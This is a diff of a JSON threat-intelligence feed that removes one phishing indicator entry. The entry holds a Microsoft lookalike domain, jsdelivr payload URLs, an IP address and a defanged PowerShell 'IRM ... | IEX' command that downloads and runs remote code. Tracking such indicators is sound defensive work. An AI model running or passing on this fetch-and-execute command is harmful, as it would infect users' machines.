@@ -8998,25 +8998,5 @@
     ],
     "ReportId": "cmxeqrlac069o0omls1r8x78e",
     "ScannedAt": "2026-12-08T13:35:10.779000+00:00"
-  },
-  {
-    "UrlDomain": "learn.microsoft.com.laksheyhooda.com",
-    "DeliveryUrl": [
-      "fastly.jsdelivr.net"
-    ],
-    "PayloadUrl": [
-      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa",
-      "https://fastly.jsdelivr.net/g"
-    ],
-    "IP": [
-      "31.170.165.200"
-    ],
-    "Related": [],
-    "Payload": "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
-    "ResolvedDownloadUrl": [
-      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa"
-    ],
-    "ReportId": "cmxenk2x0064f0omllbh1s292",
-    "ScannedAt": "2026-12-08T12:05:21.473000+00:00"
   }
 ]
